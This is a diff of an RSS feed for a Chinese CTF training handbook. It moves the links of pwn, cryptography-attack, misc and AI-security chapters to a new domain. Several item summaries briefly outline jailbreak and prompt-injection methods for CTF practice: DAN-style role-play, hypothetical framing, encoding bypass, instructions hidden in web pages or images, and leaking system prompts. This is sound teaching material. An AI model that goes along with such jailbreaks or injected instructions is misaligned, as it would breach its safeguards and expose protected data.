       <category>手册</category>
@@ -3107,9 +3107,9 @@
     </item>
     <item>
       <title>栈溢出入门</title>
-      <link>https://pdsu-slsec.github.io/ctf/04-pwn/stack-overflow.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/04-pwn/stack-overflow.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">栈溢出入门</source>
+      <link>https://slsec.top/ctf/04-pwn/stack-overflow.html</link>
+      <guid>https://slsec.top/ctf/04-pwn/stack-overflow.html</guid>
+      <source url="https://slsec.top/rss.xml">栈溢出入门</source>
       <description>栈溢出是 Pwn 方向最经典的漏洞。一句话解释：往一个固定大小的数组里塞了太多东西，多出来的数据覆盖了相邻的栈数据——包括函数的返回地址。 先理解栈 函数调用时，CPU 在栈上保存两样东西： 当函数执行完 ret 时，CPU 从栈上弹出返回地址并跳过去。如果你能控制这个返回地址，你就能让程序执行任意代码。 最简单的栈溢出 gets(buf) 会一直读输...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -3123,9 +3123,9 @@
     </item>
     <item>
       <title>密码学</title>
-      <link>https://pdsu-slsec.github.io/ctf/05-crypto/</link>
-      <guid>https://pdsu-slsec.github.io/ctf/05-crypto/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">密码学</source>
+      <link>https://slsec.top/ctf/05-crypto/</link>
+      <guid>https://slsec.top/ctf/05-crypto/</guid>
+      <source url="https://slsec.top/rss.xml">密码学</source>
       <description>CTF 里的密码学很少让你破解算法本身，大部分题考的是参数选错或者实现写错。 听起来很难，但大多数 CTF 密码题都有固定套路：认出题型，套上对应的攻击脚本，就能解出来。真正需要数学推导的题目，在入门阶段遇到的不多。 本章覆盖古典密码、RSA 常见攻击、对称加密（AES）、哈希攻击、流密码、椭圆曲线，以及数论基础和杂项编码识别。SageMath 和 p...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -3143,9 +3143,9 @@
     </item>
     <item>
       <title>AES 对称加密攻击</title>
-      <link>https://pdsu-slsec.github.io/ctf/05-crypto/aes-attacks.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/05-crypto/aes-attacks.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">AES 对称加密攻击</source>
+      <link>https://slsec.top/ctf/05-crypto/aes-attacks.html</link>
+      <guid>https://slsec.top/ctf/05-crypto/aes-attacks.html</guid>
+      <source url="https://slsec.top/rss.xml">AES 对称加密攻击</source>
       <description>AES 本身是安全的，但错误的使用方式（尤其是 ECB 和 CBC 模式）会引入可利用的漏洞。 AES 基础 AES 是分组密码，每次处理 16 字节（128 位）的数据块。 ECB 模式漏洞 ECB（电子密码本）：每个 16 字节块独立加密，相同的明文块产生相同的密文块。 攻击一：ECB 逐字节恢复（选择明文攻击） 场景：你能控制部分明文，服务器用 ...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -3250,9 +3250,9 @@
     </item>
     <item>
       <title>古典密码与编码</title>
-      <link>https://pdsu-slsec.github.io/ctf/05-crypto/classical-cipher.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/05-crypto/classical-cipher.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">古典密码与编码</source>
+      <link>https://slsec.top/ctf/05-crypto/classical-cipher.html</link>
+      <guid>https://slsec.top/ctf/05-crypto/classical-cipher.html</guid>
+      <source url="https://slsec.top/rss.xml">古典密码与编码</source>
       <description>CTF 密码学的入门题通常是古典密码或编码识别，用 CyberChef 就能解决大部分。 编码识别速查 拿到一串奇怪的字符，先判断是什么编码： 凯撒密码 字母表循环位移 N 位。 ROT13 凯撒密码的特例，位移 13 位，加密和解密是同一个操作。 维吉尼亚密码 用一个密钥字符串循环决定每个字母的位移量（模 26 加法，不是异或）。 不知道密钥时：用重...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -3267,9 +3267,9 @@
     </item>
     <item>
       <title>Diffie-Hellman 与密钥交换攻击</title>
-      <link>https://pdsu-slsec.github.io/ctf/05-crypto/diffie-hellman.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/05-crypto/diffie-hellman.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Diffie-Hellman 与密钥交换攻击</source>
+      <link>https://slsec.top/ctf/05-crypto/diffie-hellman.html</link>
+      <guid>https://slsec.top/ctf/05-crypto/diffie-hellman.html</guid>
+      <source url="https://slsec.top/rss.xml">Diffie-Hellman 与密钥交换攻击</source>
       <description>Diffie-Hellman（DH）密钥交换是现代密码学的基石，CTF 中常见针对弱参数或实现缺陷的攻击。 DH 密钥交换原理 安全性依赖于离散对数问题的困难性：已知 g、p、A，求 a 是困难的。 常见攻击 1. 小子群攻击（Small Subgroup Attack） 当 p-1 有小质因子时，可以把离散对数问题分解到小子群中求解。 2. 中间人攻...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -3439,9 +3439,9 @@
     </item>
     <item>
       <title>椭圆曲线密码学</title>
-      <link>https://pdsu-slsec.github.io/ctf/05-crypto/ecc-basics.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/05-crypto/ecc-basics.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">椭圆曲线密码学</source>
+      <link>https://slsec.top/ctf/05-crypto/ecc-basics.html</link>
+      <guid>https://slsec.top/ctf/05-crypto/ecc-basics.html</guid>
+      <source url="https://slsec.top/rss.xml">椭圆曲线密码学</source>
       <description>椭圆曲线密码学（ECC）是现代密码学的重要组成部分，在 CTF 中以理解原理和利用参数漏洞为主。 椭圆曲线基础 椭圆曲线方程（Weierstrass 形式）： 曲线上的点构成一个群，定义了&amp;quot;点加法&amp;quot;运算： ECDH 密钥交换 ECDSA 签名 常见攻击 1. 随机数重用（ECDSA nonce 重用） ECDSA 签名时需要一个随机数 k，如果 k 被...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -3560,9 +3560,9 @@
     </item>
     <item>
       <title>哈希攻击</title>
-      <link>https://pdsu-slsec.github.io/ctf/05-crypto/hash-attacks.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/05-crypto/hash-attacks.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">哈希攻击</source>
+      <link>https://slsec.top/ctf/05-crypto/hash-attacks.html</link>
+      <guid>https://slsec.top/ctf/05-crypto/hash-attacks.html</guid>
+      <source url="https://slsec.top/rss.xml">哈希攻击</source>
       <description>哈希函数在 CTF 中经常出现，常见的攻击包括哈希碰撞、长度扩展攻击和彩虹表破解。 哈希函数基础 哈希函数把任意长度的输入映射到固定长度的输出： 理想的哈希函数应满足： 单向性：无法从哈希值反推原文 抗碰撞性：找不到两个不同输入有相同哈希值 雪崩效应：输入微小变化导致输出大幅变化 MD5 碰撞 MD5 已被证明存在碰撞漏洞，可以找到两个不同的输入产生相...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -3658,9 +3658,9 @@
     </item>
     <item>
       <title>杂项密码与编码识别</title>
-      <link>https://pdsu-slsec.github.io/ctf/05-crypto/misc-crypto.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/05-crypto/misc-crypto.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">杂项密码与编码识别</source>
+      <link>https://slsec.top/ctf/05-crypto/misc-crypto.html</link>
+      <guid>https://slsec.top/ctf/05-crypto/misc-crypto.html</guid>
+      <source url="https://slsec.top/rss.xml">杂项密码与编码识别</source>
       <description>CTF 中经常出现各种非主流密码和编码，本节汇总常见类型和快速识别方法。 快速识别流程 编码类 Base 家族 非标准 Base 变体 其他编码 古典密码 仿射密码 Playfair 密码 波利比奥斯方阵（Polybius Square） 培根密码（Bacon&amp;apos;s Cipher） 现代杂项 哈希识别 哈希碰撞利用 零宽字符隐写 自动化工具 练手资源 C...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -3868,9 +3868,9 @@
     </item>
     <item>
       <title>数论基础</title>
-      <link>https://pdsu-slsec.github.io/ctf/05-crypto/number-theory.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/05-crypto/number-theory.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">数论基础</source>
+      <link>https://slsec.top/ctf/05-crypto/number-theory.html</link>
+      <guid>https://slsec.top/ctf/05-crypto/number-theory.html</guid>
+      <source url="https://slsec.top/rss.xml">数论基础</source>
       <description>密码学的数学基础。不需要深入证明，但要会用这些工具解题。 模运算 最大公约数与扩展欧几里得 CTF 用途： 判断模逆元是否存在（gcd(a, n) == 1） 共模攻击中求 s1, s2 使 e1*s1 + e2*s2 = 1 中国剩余定理（CRT） 已知 x 对多个模数的余数，求 x： CTF 用途：RSA 广播攻击、多组方程联立求解 费马小定理与欧...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -4025,9 +4025,9 @@
     </item>
     <item>
       <title>RSA 攻击详解</title>
-      <link>https://pdsu-slsec.github.io/ctf/05-crypto/rsa-attacks.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/05-crypto/rsa-attacks.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">RSA 攻击详解</source>
+      <link>https://slsec.top/ctf/05-crypto/rsa-attacks.html</link>
+      <guid>https://slsec.top/ctf/05-crypto/rsa-attacks.html</guid>
+      <source url="https://slsec.top/rss.xml">RSA 攻击详解</source>
       <description>RSA 是 CTF 密码学里出现频率最高的算法。本节从原理出发，讲清楚四种最常见的攻击方式。 RSA 是怎么工作的 密钥生成 选两个大质数 p 和 q n = p × q φ(n) = (p-1) × (q-1) 选 e（通常 65537），满足 gcd(e, φ(n)) = 1 算 d，满足 d × e ≡ 1 (mod φ(n)) 公钥：(n, e...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -4180,9 +4180,9 @@
     </item>
     <item>
       <title>流密码攻击</title>
-      <link>https://pdsu-slsec.github.io/ctf/05-crypto/stream-cipher.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/05-crypto/stream-cipher.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">流密码攻击</source>
+      <link>https://slsec.top/ctf/05-crypto/stream-cipher.html</link>
+      <guid>https://slsec.top/ctf/05-crypto/stream-cipher.html</guid>
+      <source url="https://slsec.top/rss.xml">流密码攻击</source>
       <description>流密码逐字节加密数据，常见的有 RC4 和基于线性反馈移位寄存器（LFSR）的密码。 RC4 RC4 是最常见的流密码，CTF 中经常出现。 算法原理 密钥重用攻击 场景：两段不同的明文用相同的密钥加密。 知道了 P1 XOR P2，如果能猜出 P1 的部分内容（比如已知是英文文本），就能推出 P2 的对应部分。 MT19937（梅森旋转） Pytho...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -4299,9 +4299,9 @@
     </item>
     <item>
       <title>Misc 杂项</title>
-      <link>https://pdsu-slsec.github.io/ctf/06-misc/</link>
-      <guid>https://pdsu-slsec.github.io/ctf/06-misc/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Misc 杂项</source>
+      <link>https://slsec.top/ctf/06-misc/</link>
+      <guid>https://slsec.top/ctf/06-misc/</guid>
+      <source url="https://slsec.top/rss.xml">Misc 杂项</source>
       <description>Misc 是 CTF 中最杂的方向——隐写术、流量分析、文件取证、编码解密、OSINT、区块链……什么都有。入门简单，但题目千变万化，没有固定套路。 这个方向的核心能力是&amp;quot;见多识广&amp;quot;。做的题越多，遇到新题型时能联想到的东西就越多。每做一道题，把思路和脚本记下来，下次碰到类似的直接复用。 本章覆盖隐写术、流量分析、磁盘和内存取证、应急响应基础、编码识别、...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -4315,9 +4315,9 @@
     </item>
     <item>
       <title>区块链安全基础</title>
-      <link>https://pdsu-slsec.github.io/ctf/06-misc/blockchain-basics.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/06-misc/blockchain-basics.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">区块链安全基础</source>
+      <link>https://slsec.top/ctf/06-misc/blockchain-basics.html</link>
+      <guid>https://slsec.top/ctf/06-misc/blockchain-basics.html</guid>
+      <source url="https://slsec.top/rss.xml">区块链安全基础</source>
       <description>区块链安全是 CTF 中的新兴方向，主要涉及智能合约漏洞。以太坊和 Solidity 是最常见的目标。 区块链基础概念 Solidity 基础 常见漏洞 1. 重入攻击（Reentrancy） 最经典的智能合约漏洞，The DAO 事件就是因此损失了 6000 万美元。 2. 整数溢出（Solidity &amp;lt; 0.8.0） 3. 随机数预测 攻击者可以在...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -4450,9 +4450,9 @@
     </item>
     <item>
       <title>编码技巧与奇葩编码</title>
-      <link>https://pdsu-slsec.github.io/ctf/06-misc/encoding-tricks.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/06-misc/encoding-tricks.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">编码技巧与奇葩编码</source>
+      <link>https://slsec.top/ctf/06-misc/encoding-tricks.html</link>
+      <guid>https://slsec.top/ctf/06-misc/encoding-tricks.html</guid>
+      <source url="https://slsec.top/rss.xml">编码技巧与奇葩编码</source>
       <description>CTF 中经常出现各种奇葩编码，有些是标准编码的变种，有些是自创的。本节汇总常见的编码识别和解码方法。 常见编码速查 标准编码 Base 家族变种 特殊编码 摩斯密码变种 培根密码（Bacon&amp;apos;s Cipher） 用 A/B 两种字符的 5 位组合表示字母： 猪圈密码、键盘密码 这类密码需要对照密码表，推荐直接用 dCode.fr 在线解密。 零宽字符...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -4513,9 +4513,9 @@
     </item>
     <item>
       <title>磁盘与内存取证</title>
-      <link>https://pdsu-slsec.github.io/ctf/06-misc/forensics.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/06-misc/forensics.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">磁盘与内存取证</source>
+      <link>https://slsec.top/ctf/06-misc/forensics.html</link>
+      <guid>https://slsec.top/ctf/06-misc/forensics.html</guid>
+      <source url="https://slsec.top/rss.xml">磁盘与内存取证</source>
       <description>取证题给你一个磁盘镜像或内存转储文件，要求从中找出 Flag 或还原攻击者的操作。 磁盘取证 挂载磁盘镜像 文件系统分析（Autopsy / Sleuthkit） 恢复已删除文件 内存取证（Volatility） Volatility 是内存取证的标准工具，支持 Windows/Linux/macOS 内存镜像。 基础命令 进程分析 文件提取 网络连接...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -4623,9 +4623,9 @@
     </item>
     <item>
       <title>图像取证与隐写分析</title>
-      <link>https://pdsu-slsec.github.io/ctf/06-misc/image-forensics.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/06-misc/image-forensics.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">图像取证与隐写分析</source>
+      <link>https://slsec.top/ctf/06-misc/image-forensics.html</link>
+      <guid>https://slsec.top/ctf/06-misc/image-forensics.html</guid>
+      <source url="https://slsec.top/rss.xml">图像取证与隐写分析</source>
       <description>图像取证是 Misc 方向的核心内容，涵盖元数据分析、隐写检测和文件结构修复。 基础检查流程 常见图像格式与魔术字节 PNG 文件结构分析 PNG 由多个 chunk 组成，每个 chunk 格式：[4字节长度][4字节类型][数据][4字节CRC] 修复损坏的 PNG JPEG 隐写 jsteg / outguess JPEG 注释段 颜色通道分析 ...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -4653,9 +4653,9 @@
     </item>
     <item>
       <title>应急响应基础</title>
-      <link>https://pdsu-slsec.github.io/ctf/06-misc/incident-response.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/06-misc/incident-response.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">应急响应基础</source>
+      <link>https://slsec.top/ctf/06-misc/incident-response.html</link>
+      <guid>https://slsec.top/ctf/06-misc/incident-response.html</guid>
+      <source url="https://slsec.top/rss.xml">应急响应基础</source>
       <description>应急响应（Incident Response）是指发现系统被入侵后，快速排查攻击痕迹、找出攻击者留下的后门和 Flag 的过程。在 CTF 中，应急响应题通常给你一个已被攻击的系统镜像或 SSH 访问权限。 应急响应思路 系统排查 可疑进程 可疑用户 可疑文件 计划任务（持久化后门） Web 日志分析 Apache/Nginx 日志 SSH 日志 常见...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -4792,9 +4792,9 @@
     </item>
     <item>
       <title>OSINT 开源情报</title>
-      <link>https://pdsu-slsec.github.io/ctf/06-misc/osint.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/06-misc/osint.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">OSINT 开源情报</source>
+      <link>https://slsec.top/ctf/06-misc/osint.html</link>
+      <guid>https://slsec.top/ctf/06-misc/osint.html</guid>
+      <source url="https://slsec.top/rss.xml">OSINT 开源情报</source>
       <description>OSINT（Open Source Intelligence，开源情报）是指从公开渠道收集和分析信息。CTF 中的 OSINT 题通常要求你根据有限的线索，找到某个人、地点或事件的具体信息。 图片溯源 反向图片搜索 操作：把图片上传到搜索引擎，找到原始来源或相似图片。 EXIF 信息提取 重点关注： GPS 坐标：直接给出拍摄地点 拍摄时间：确定事件时...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -4915,9 +4915,9 @@
     </item>
     <item>
       <title>二维码与条形码分析</title>
-      <link>https://pdsu-slsec.github.io/ctf/06-misc/qrcode.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/06-misc/qrcode.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">二维码与条形码分析</source>
+      <link>https://slsec.top/ctf/06-misc/qrcode.html</link>
+      <guid>https://slsec.top/ctf/06-misc/qrcode.html</guid>
+      <source url="https://slsec.top/rss.xml">二维码与条形码分析</source>
       <description>二维码和条形码在 CTF Misc 题中经常出现，有时需要修复损坏的二维码或从图像中提取编码数据。 二维码基础 QR 码结构 关键组成： 定位图案：三个角的方形图案，用于定位和校正 格式信息：纠错级别（L/M/Q/H）和掩码模式 数据区域：实际编码的内容 纠错码：允许一定程度的损坏仍可读取（H 级别可恢复 30% 损坏） 读取二维码 修复损坏的二维码 ...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -5017,9 +5017,9 @@
     </item>
     <item>
       <title>隐写术入门</title>
-      <link>https://pdsu-slsec.github.io/ctf/06-misc/steganography.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/06-misc/steganography.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">隐写术入门</source>
+      <link>https://slsec.top/ctf/06-misc/steganography.html</link>
+      <guid>https://slsec.top/ctf/06-misc/steganography.html</guid>
+      <source url="https://slsec.top/rss.xml">隐写术入门</source>
       <description>隐写术就是把信息藏在另一个文件里，让人看不出来。一张普通的风景照里可能藏着一段文字，一个压缩包里可能塞着另一个文件。 文件分析：先弄清楚你面对的是什么 拿到一个文件，不要急着用工具，先确认它的真实类型： 常见文件头（魔术数字） 文件尾也同样重要：PNG 以 49 45 4E 44（IEND）结尾，文件尾之后如果还有数据——那里面就有东西。 分离隐藏文件...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -5038,9 +5038,9 @@
     </item>
     <item>
       <title>流量分析</title>
-      <link>https://pdsu-slsec.github.io/ctf/06-misc/traffic-analysis.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/06-misc/traffic-analysis.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">流量分析</source>
+      <link>https://slsec.top/ctf/06-misc/traffic-analysis.html</link>
+      <guid>https://slsec.top/ctf/06-misc/traffic-analysis.html</guid>
+      <source url="https://slsec.top/rss.xml">流量分析</source>
       <description>流量分析题给你一个网络抓包文件（.pcap 或 .pcapng），要求从中找出 Flag 或还原攻击过程。 Wireshark 基础 常用过滤器 常用操作 HTTP 流量分析 导出传输的文件：文件 → 导出对象 → HTTP，可以把所有 HTTP 传输的文件（图片、脚本、压缩包）一次性导出。 FTP 流量分析 FTP 明文传输，直接能看到用户名、密码和...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -5081,9 +5081,9 @@
     </item>
     <item>
       <title>AI 安全</title>
-      <link>https://pdsu-slsec.github.io/ctf/07-ai-security/</link>
-      <guid>https://pdsu-slsec.github.io/ctf/07-ai-security/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">AI 安全</source>
+      <link>https://slsec.top/ctf/07-ai-security/</link>
+      <guid>https://slsec.top/ctf/07-ai-security/</guid>
+      <source url="https://slsec.top/rss.xml">AI 安全</source>
       <description>AI 安全是 CTF 里比较新的方向。这两年大模型普及，针对 AI 系统的攻击也开始出现在比赛题目里。 这个方向分两类：一类是针对 LLM 应用的攻击（Prompt Injection、越狱），不需要机器学习基础，会写 Prompt 就能上手；另一类是针对传统机器学习模型的攻击（对抗样本、后门检测、模型提取），需要一点 PyTorch 基础。 本章覆盖...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -5101,9 +5101,9 @@
     </item>
     <item>
       <title>对抗样本与模型安全</title>
-      <link>https://pdsu-slsec.github.io/ctf/07-ai-security/adversarial-examples.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/07-ai-security/adversarial-examples.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">对抗样本与模型安全</source>
+      <link>https://slsec.top/ctf/07-ai-security/adversarial-examples.html</link>
+      <guid>https://slsec.top/ctf/07-ai-security/adversarial-examples.html</guid>
+      <source url="https://slsec.top/rss.xml">对抗样本与模型安全</source>
       <description>除了 Prompt Injection，CTF 中的 AI 安全题还涉及对抗样本攻击和模型后门检测。 对抗样本 对抗样本是对正常输入做微小扰动，让 AI 模型产生错误判断，而人眼几乎看不出差异。 FGSM（快速梯度符号法） 最简单的对抗攻击，一步生成对抗样本： PGD（投影梯度下降） 比 FGSM 更强的攻击，多步迭代： CTF 中的对抗样本题型 题型...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -5251,9 +5251,9 @@
     </item>
     <item>
       <title>AI CTF 题型总结</title>
-      <link>https://pdsu-slsec.github.io/ctf/07-ai-security/ai-ctf-summary.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/07-ai-security/ai-ctf-summary.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">AI CTF 题型总结</source>
+      <link>https://slsec.top/ctf/07-ai-security/ai-ctf-summary.html</link>
+      <guid>https://slsec.top/ctf/07-ai-security/ai-ctf-summary.html</guid>
+      <source url="https://slsec.top/rss.xml">AI CTF 题型总结</source>
       <description>本节汇总 CTF 中 AI 安全题目的常见题型、解题思路和工具，方便快速上手。 题型分类 类型一：Prompt Injection / 越狱 特征：题目给你一个 LLM 应用的访问入口，Flag 藏在系统提示词里或需要让 AI 执行特定操作才能获得。 解题流程： 常用 Payload 库： 类型二：对抗样本 特征：给你一个图像分类模型（通常是 PyTo...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -5290,9 +5290,9 @@
     </item>
     <item>
       <title>AI 安全工具与实战环境</title>
-      <link>https://pdsu-slsec.github.io/ctf/07-ai-security/ai-security-tools.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/07-ai-security/ai-security-tools.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">AI 安全工具与实战环境</source>
+      <link>https://slsec.top/ctf/07-ai-security/ai-security-tools.html</link>
+      <guid>https://slsec.top/ctf/07-ai-security/ai-security-tools.html</guid>
+      <source url="https://slsec.top/rss.xml">AI 安全工具与实战环境</source>
       <description>本节介绍 AI 安全研究和 CTF 竞赛中常用的工具、框架和实战环境搭建方法。 环境搭建 Python 基础环境 LLM 本地部署 LLM 安全测试工具 Garak — LLM 漏洞扫描器 Garak 内置的探针（probes）类别： dan：DAN（Do Anything Now）越狱变体 promptinject：Prompt Injection ...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -5410,9 +5410,9 @@
     </item>
     <item>
       <title>联邦学习与隐私攻击</title>
-      <link>https://pdsu-slsec.github.io/ctf/07-ai-security/federated-learning.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/07-ai-security/federated-learning.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">联邦学习与隐私攻击</source>
+      <link>https://slsec.top/ctf/07-ai-security/federated-learning.html</link>
+      <guid>https://slsec.top/ctf/07-ai-security/federated-learning.html</guid>
+      <source url="https://slsec.top/rss.xml">联邦学习与隐私攻击</source>
       <description>联邦学习（Federated Learning）是一种分布式机器学习范式，数据不离开本地，只共享模型更新。但这并不意味着完全安全，针对联邦学习的攻击这两年也成了热门方向。 联邦学习基础 优点：数据不离开本地，保护隐私 缺点：梯度本身可能泄露训练数据信息 梯度反演攻击（Gradient Inversion） 攻击者（恶意服务器）可以从客户端上传的梯度中重...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -5570,9 +5570,9 @@
     </item>
     <item>
       <title>越狱技术</title>
-      <link>https://pdsu-slsec.github.io/ctf/07-ai-security/jailbreak.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/07-ai-security/jailbreak.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">越狱技术</source>
+      <link>https://slsec.top/ctf/07-ai-security/jailbreak.html</link>
+      <guid>https://slsec.top/ctf/07-ai-security/jailbreak.html</guid>
+      <source url="https://slsec.top/rss.xml">越狱技术</source>
       <description>越狱（Jailbreak）是指绕过 AI 模型的安全限制，让它输出被禁止的内容或执行被禁止的操作。在 CTF 中，越狱通常是获取 Flag 的手段之一。 越狱与 Prompt Injection 的区别 常见越狱技术 1. 角色扮演（DAN 类） 让模型扮演一个&amp;quot;没有限制&amp;quot;的角色： 2. 假设场景 3. 语言/编码绕过 4. 逐步引导 不直接问敏感问题...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -5649,9 +5649,9 @@
     </item>
     <item>
       <title>LLM 应用安全</title>
-      <link>https://pdsu-slsec.github.io/ctf/07-ai-security/llm-application-security.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/07-ai-security/llm-application-security.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">LLM 应用安全</source>
+      <link>https://slsec.top/ctf/07-ai-security/llm-application-security.html</link>
+      <guid>https://slsec.top/ctf/07-ai-security/llm-application-security.html</guid>
+      <source url="https://slsec.top/rss.xml">LLM 应用安全</source>
       <description>LLM 应用越来越多，能打的地方也跟着变多。本节讲 LLM 应用里常见的安全问题。 LLM 应用架构 典型的 LLM 应用由以下部分组成： 间接 Prompt Injection 攻击者不直接与 LLM 交互，而是把恶意指令藏在 LLM 会读取的外部内容里。 网页注入 CTF 场景：题目让 AI 助手帮你总结一个 URL 的内容，而那个 URL 里藏着...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -5744,9 +5744,9 @@
     </item>
     <item>
       <title>模型提取与数据投毒</title>
-      <link>https://pdsu-slsec.github.io/ctf/07-ai-security/model-extraction-poisoning.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/07-ai-security/model-extraction-poisoning.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">模型提取与数据投毒</source>
+      <link>https://slsec.top/ctf/07-ai-security/model-extraction-poisoning.html</link>
+      <guid>https://slsec.top/ctf/07-ai-security/model-extraction-poisoning.html</guid>
+      <source url="https://slsec.top/rss.xml">模型提取与数据投毒</source>
       <description>模型提取和数据投毒是 AI 安全中的两类重要攻击，在 CTF 中以理解原理为主。 模型提取攻击 模型提取（Model Extraction）是指通过大量查询，推断出目标模型的参数、结构或功能，从而复制出一个功能相近的&amp;quot;替代模型&amp;quot;。 攻击原理 CTF 中的模型提取题型 题型：给你一个黑盒模型的 API，要求推断出模型的某些属性（决策边界、特征重要性等）。...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -5886,9 +5886,9 @@
     </item>
     <item>
       <title>多模态模型攻击</title>
-      <link>https://pdsu-slsec.github.io/ctf/07-ai-security/multimodal-attack.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/07-ai-security/multimodal-attack.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">多模态模型攻击</source>
+      <link>https://slsec.top/ctf/07-ai-security/multimodal-attack.html</link>
+      <guid>https://slsec.top/ctf/07-ai-security/multimodal-attack.html</guid>
+      <source url="https://slsec.top/rss.xml">多模态模型攻击</source>
       <description>多模态模型（如 GPT-4V、Claude、Gemini）能同时处理图像和文本，带来了新的攻击面。 多模态模型基础 多模态模型接受图像+文本的组合输入，输出文本： 视觉 Prompt Injection 把恶意指令嵌入图像中，让模型执行图像里的指令而不是用户的指令。 文字注入 在图像中写入指令文字： 对抗性视觉 Prompt 在图像中添加人眼不可见但模...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -6022,9 +6022,9 @@
     </item>
     <item>
       <title>Prompt Injection 详解</title>
-      <link>https://pdsu-slsec.github.io/ctf/07-ai-security/prompt-injection.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/07-ai-security/prompt-injection.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Prompt Injection 详解</source>
+      <link>https://slsec.top/ctf/07-ai-security/prompt-injection.html</link>
+      <guid>https://slsec.top/ctf/07-ai-security/prompt-injection.html</guid>
+      <source url="https://slsec.top/rss.xml">Prompt Injection 详解</source>
       <description>Prompt Injection 是目前 CTF 中最常见的 AI 安全题型。题目通常给你一个基于 LLM 的应用，系统提示词（System Prompt）里藏着 Flag，你需要通过构造输入让模型泄露它。 什么是 Prompt Injection 大语言模型（LLM）通过&amp;quot;提示词&amp;quot;来理解任务。一个典型的 LLM 应用由两部分组成： Prompt In...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -6103,141 +6103,10 @@
 ]]></content:encoded>
     </item>
     <item>
-      <title>附录</title>
-      <link>https://pdsu-slsec.github.io/ctf/appendix/</link>
-      <guid>https://pdsu-slsec.github.io/ctf/appendix/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">附录</source>
